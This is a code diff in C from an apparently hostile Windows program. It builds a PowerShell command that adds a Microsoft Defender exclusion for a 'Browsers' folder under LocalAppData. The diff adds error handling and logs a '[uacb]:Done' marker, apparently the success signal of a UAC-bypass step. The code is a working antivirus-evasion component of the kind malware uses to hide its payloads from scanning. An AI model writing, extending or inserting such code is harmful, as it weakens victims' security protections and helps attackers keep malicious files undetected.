@@ -100,7 +100,9 @@ void entry(void) {
     STARTUPINFOW startup;
     PROCESS_INFORMATION process;
     WCHAR commandLine[] = L"powershell.exe -NoLogo -NoExit -Command "
-    L"\"Add-MpPreference -ExclusionPath (Join-Path $env:LOCALAPPDATA  'Browsers')\"";
+        L"\"$ErrorActionPreference = 'Stop'; "
+        L"Add-MpPreference -ExclusionPath (Join-Path $env:LOCALAPPDATA 'Browsers'); "
+        "if ($?) { Add-Content -Path (Join-Path $env:LOCALAPPDATA 'Browsers\\logs.txt') -Value '[uacb]:Done' }\"";
     WCHAR desktop[] = L"winsta0\\default";
     WCHAR title[TITLE_CAPACITY];
     DWORD integrityRid;
